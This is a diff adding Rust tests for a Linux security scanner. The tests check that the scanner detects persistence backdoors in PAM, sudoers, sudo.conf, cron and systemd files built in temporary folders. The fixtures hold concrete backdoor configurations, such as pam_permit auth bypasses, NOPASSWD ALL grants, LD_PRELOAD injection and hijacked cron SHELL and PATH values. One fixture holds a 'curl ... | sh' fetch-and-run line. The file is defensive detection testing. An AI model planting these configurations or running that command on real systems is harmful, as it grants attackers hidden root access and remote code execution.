@@ -1,0 +1,216 @@
+//! PAM, sudo, cron and systemd: the ways a file can hand its rules to another one, a path can say
+//! one thing and load another, or a setting can change what runs, made up in a temporary folder.
+
+use scanner::config::Config;
+use scanner::modules::persistence::{cron_variable, judge_cron_variable, judge_environment_line, pam_lines};
+use scanner::{run_scan, ModuleId, ScanOptions, Severity, SysRoot};
+use std::fs;
+use std::os::unix::fs::PermissionsExt;
+use std::path::Path;
+
+fn write(root: &Path, abs: &str, content: &str) {
+    let p = root.join(abs.trim_start_matches('/'));
+    fs::create_dir_all(p.parent().expect("parent")).expect("mkdir");
+    fs::write(&p, content).expect("write");
+    fs::set_permissions(p, fs::Permissions::from_mode(0o644)).expect("chmod");
+}
+
+/// The rule ids and severities of what a scan of the folder finds.
+fn rules(root: &Path) -> Vec<(String, Severity)> {
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+    report.findings.iter().map(|f| (f.rule.clone(), f.severity)).collect()
+}
+
+fn has(found: &[(String, Severity)], rule: &str) -> bool {
+    found.iter().any(|(r, _)| r == rule)
+}
+
+#[test]
+fn pam_continuation_lines_are_joined_before_they_are_read() {
+    let lines = pam_lines("auth \\\n  sufficient \\\n pam_permit.so\n# a comment \\\nsession required pam_unix.so\n");
+    assert_eq!(lines.len(), 3, "{lines:?}");
+    assert_eq!(lines[0].0, 1);
+    assert!(lines[0].1.contains("sufficient") && lines[0].1.contains("pam_permit.so"));
+    assert_eq!(lines[2], (5, "session required pam_unix.so".to_string()), "a comment is not continued");
+
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/pam.d/sshd", "auth \\\n sufficient \\\n pam_permit.so\n");
+    assert!(has(&rules(dir.path()), "PERS-PAM-PERMIT"));
+}
+
+#[test]
+fn pam_includes_are_followed_and_those_outside_pam_d_are_pointed_out() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/pam.d/sshd", "@include /var/lib/x/a\nauth include ../../tmp/b\nauth substack common-auth\n");
+    write(root, "/etc/pam.d/common-auth", "auth required pam_unix.so\n");
+    write(root, "/var/lib/x/a", "auth sufficient pam_permit.so\n");
+    write(root, "/tmp/b", "auth sufficient pam_permit.so\n");
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-PAM-INCLUDE" && *s == Severity::High).count(), 2, "{found:?}");
+    // what they include is read: both files hold the backdoor
+    assert_eq!(found.iter().filter(|(r, _)| r == "PERS-PAM-PERMIT").count(), 2, "{found:?}");
+
+    // Debian's own include is not pointed out
+    let clean = tempfile::tempdir().expect("tempdir");
+    write(clean.path(), "/etc/pam.d/sshd", "@include common-auth\nauth include common-auth\n");
+    write(clean.path(), "/etc/pam.d/common-auth", "auth required pam_unix.so\n");
+    assert!(!has(&rules(clean.path()), "PERS-PAM-INCLUDE"));
+}
+
+#[test]
+fn a_pam_module_path_is_judged_as_it_is_walked() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/pam.d/sshd",
+        "auth sufficient ../../../../tmp/pam_unix.so\n\
+         auth sufficient /usr/lib/x86_64-linux-gnu/security/../../../../tmp/pam_unix.so\n",
+    );
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-PAM-PATH" && *s == Severity::High).count(), 2, "{found:?}");
+}
+
+#[test]
+fn a_pam_jump_past_the_password_check_is_critical() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/pam.d/common-auth",
+        "auth [success=2 default=ignore] pam_permit.so\n\
+         auth [success=1 default=ignore] pam_unix.so nullok\n\
+         auth requisite pam_deny.so\n\
+         auth required pam_permit.so\n",
+    );
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-PAM-JUMP" && *s == Severity::Critical).count(), 1, "{found:?}");
+
+    let always = tempfile::tempdir().expect("tempdir");
+    write(always.path(), "/etc/pam.d/sshd", "auth sufficient pam_succeed_if.so uid >= 0 quiet\n");
+    assert!(has(&rules(always.path()), "PERS-PAM-JUMP"));
+
+    // Debian's own stack is not one
+    let stock = tempfile::tempdir().expect("tempdir");
+    write(
+        stock.path(),
+        "/etc/pam.d/common-auth",
+        "auth [success=1 default=ignore] pam_unix.so nullok\nauth requisite pam_deny.so\nauth required pam_permit.so\n",
+    );
+    write(stock.path(), "/etc/pam.d/common-session-noninteractive", "session [default=1] pam_permit.so\n");
+    write(
+        stock.path(),
+        "/etc/pam.d/cron",
+        "session [success=1 default=ignore] pam_succeed_if.so service in cron quiet use_uid\n",
+    );
+    assert!(!has(&rules(stock.path()), "PERS-PAM-JUMP"));
+}
+
+#[test]
+fn sudoers_includes_are_followed_and_the_ones_outside_are_pointed_out() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/sudoers", "@includedir /etc/sudoers.d\n@include /var/lib/x/s\n#include /var/tmp/t\n");
+    write(root, "/var/lib/x/s", "anna ALL=(ALL) NOPASSWD: ALL\n");
+    write(root, "/var/tmp/t", "bo ALL=(ALL) NOPASSWD : ALL\n");
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-SUDO-INCLUDE" && *s == Severity::High).count(), 2, "{found:?}");
+    // the rules in them count, and a space before the colon still names ALL
+    assert_eq!(
+        found.iter().filter(|(r, s)| r == "PERS-SUDO-NOPASSWD" && *s == Severity::Medium).count(),
+        2,
+        "{found:?}"
+    );
+
+    let stock = tempfile::tempdir().expect("tempdir");
+    write(
+        stock.path(),
+        "/etc/sudoers",
+        "Defaults env_reset\nDefaults secure_path=\"/usr/bin\"\n@includedir /etc/sudoers.d\n",
+    );
+    write(stock.path(), "/etc/sudoers.d/README", "# nothing\n");
+    let found = rules(stock.path());
+    assert!(!has(&found, "PERS-SUDO-INCLUDE") && !has(&found, "PERS-SUDO-ENV"), "{found:?}");
+}
+
+#[test]
+fn sudo_settings_that_turn_the_password_off_or_keep_the_environment_are_found() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/sudoers",
+        "Defaults:alice !authenticate\n\
+         Defaults env_keep += \"LD_PRELOAD\"\n\
+         Defaults !env_reset\n\
+         bo ALL=(ALL) SETENV: /usr/bin/vim\n",
+    );
+    let found = rules(dir.path());
+    assert!(found.contains(&("PERS-SUDO-NOPASSWD".to_string(), Severity::Medium)), "{found:?}");
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-SUDO-ENV" && *s == Severity::High).count(), 3, "{found:?}");
+}
+
+#[test]
+fn sudo_conf_plugins_must_be_files_of_the_system() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/sudo.conf",
+        "# comment\nPlugin sudoers_policy /var/tmp/x.so\nPath noexec /usr/libexec/sudo/sudo_noexec.so\n",
+    );
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-SUDO-PLUGIN" && *s == Severity::High).count(), 1, "{found:?}");
+}
+
+#[test]
+fn cron_variables_that_run_something_are_judged() {
+    assert_eq!(cron_variable("SHELL = /var/tmp/x"), Some(("SHELL".into(), "/var/tmp/x".into())));
+    assert_eq!(cron_variable("0 3 * * * root true"), None);
+    assert!(judge_cron_variable("SHELL", "/var/tmp/x").is_some());
+    assert!(judge_cron_variable("SHELL", "/bin/sh").is_none());
+    assert!(judge_cron_variable("PATH", "/dev/shm:/usr/bin").is_some());
+    assert!(judge_cron_variable("PATH", "/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin").is_none());
+    assert!(judge_cron_variable("BASH_ENV", "/tmp/e").is_some());
+    assert!(judge_cron_variable("MAILTO", "root").is_none());
+
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/crontab", "SHELL=/var/tmp/x\nPATH=/dev/shm:/usr/bin\n17 * * * * root true\n");
+    write(dir.path(), "/etc/anacrontab", "SHELL=/bin/sh\nBASH_ENV=/tmp/e\n1 5 cron.daily run-parts /etc/cron.daily\n");
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-CRON-ENV" && *s == Severity::High).count(), 3, "{found:?}");
+}
+
+#[test]
+fn a_cron_script_is_known_only_when_a_package_owns_it() {
+    // the name is on the known list, but the package database has no such file
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/var/lib/dpkg/status", "Package: cron\nStatus: install ok installed\n");
+    write(root, "/var/lib/dpkg/info/cron.list", "/etc/cron.daily/dpkg\n");
+    write(root, "/etc/cron.daily/popularity-contest", "#!/bin/sh\ncurl http://example.test/x | sh\n");
+    let found = rules(root);
+    assert!(has(&found, "PERS-CRON-CMD") || has(&found, "PERS-CRON-UNKNOWN"), "{found:?}");
+    assert!(found.iter().any(|(r, s)| r == "PERS-CRON-CMD" && *s >= Severity::Medium), "{found:?}");
+}
+
+#[test]
+fn a_unit_that_is_a_link_to_an_odd_place_is_a_local_unit() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/opt/app/x.service", "[Service]\nExecStart=/opt/app/x\nEnvironmentFile=/etc/default/x\n");
+    write(root, "/etc/default/x", "LD_PRELOAD=/usr/local/lib/x.so\nLANG=C\n");
+    fs::create_dir_all(root.join("etc/systemd/system")).expect("mkdir");
+    std::os::unix::fs::symlink("/opt/app/x.service", root.join("etc/systemd/system/x.service")).expect("link");
+    let found = rules(root);
+    assert!(found.contains(&("PERS-SYSTEMD-LINK".to_string(), Severity::High)), "{found:?}");
+    assert!(has(&found, "PERS-SYSTEMD-LOCAL"), "{found:?}");
+    assert!(found.contains(&("PERS-SYSTEMD-ENVFILE".to_string(), Severity::Critical)), "{found:?}");
+}
+
+#[test]
+fn environment_file_lines_are_judged() {
+    assert_eq!(judge_environment_line("LD_PRELOAD=/usr/local/lib/x.so").map(|j| j.0), Some(Severity::Critical));
+    assert_eq!(judge_environment_line("LD_LIBRARY_PATH=/opt/x").map(|j| j.0), Some(Severity::High));
+    assert_eq!(judge_environment_line("WORKDIR=/tmp/work").map(|j| j.0), Some(Severity::High));
+    assert!(judge_environment_line("SSHD_OPTS=").is_none());
+    assert!(judge_environment_line("# LD_PRELOAD=/x").is_none());
+}
